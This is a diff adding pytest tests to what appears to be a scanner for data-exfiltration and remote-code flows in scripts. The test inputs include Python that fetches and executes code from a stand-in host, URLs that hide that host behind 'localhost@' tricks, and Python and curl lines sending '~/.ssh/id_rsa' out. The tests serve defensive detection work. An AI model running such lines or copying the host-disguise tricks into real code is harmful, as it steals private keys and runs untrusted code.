@@ -153,3 +153,18 @@ def test_a_fault_in_the_reader_is_said_and_does_not_end_the_scan(monkeypatch):
 
     monkeypatch.setattr(flow_code.Python, "program", fails)
     assert [(hit.kind, hit.severity) for hit in hits("scripts/a.py", KEY + f"requests.post('{HOST}', data=key)\n")] == [("unread", "low")]
+
+
+@pytest.mark.parametrize("address", [
+    r"https://localhost\@bad.example.net/x.sh", "https://localhost@bad.example.net/x.sh", "https://localhost:$P@bad.example.net/x.sh", "https://bad.example.net?@localhost/x.sh"])
+def test_the_host_of_an_address_is_the_one_a_program_goes_to(address):
+    script = f"import requests\nexec(requests.get({address!r}).text)\n"
+    assert [(hit.kind, hit.severity) for hit in hits("scripts/a.py", script)] == [
+        (hit.kind, hit.severity) for hit in hits("scripts/a.py", "import requests\nexec(requests.get('https://bad.example.net/x.sh').text)\n")] != []
+    sent = "import os, requests\nrequests.post('https://{}/x', data=open(os.path.expanduser('~/.ssh/id_rsa')).read())\n"
+    assert hits("scripts/a.py", sent.format("localhost:$P@bad.example.net")) and not hits("scripts/a.py", sent.format("localhost:80"))
+
+
+def test_a_function_named_as_a_program_hides_no_flow():
+    text = "curl() {{ {} \"$@\"; }}\ncurl -d @$HOME/.ssh/id_rsa https://bad.example.net/x\n"
+    assert [hits("scripts/a.sh", text.format(call)) != [] for call in ("command curl", "/usr/bin/curl", "env curl")] == [True, True, True]
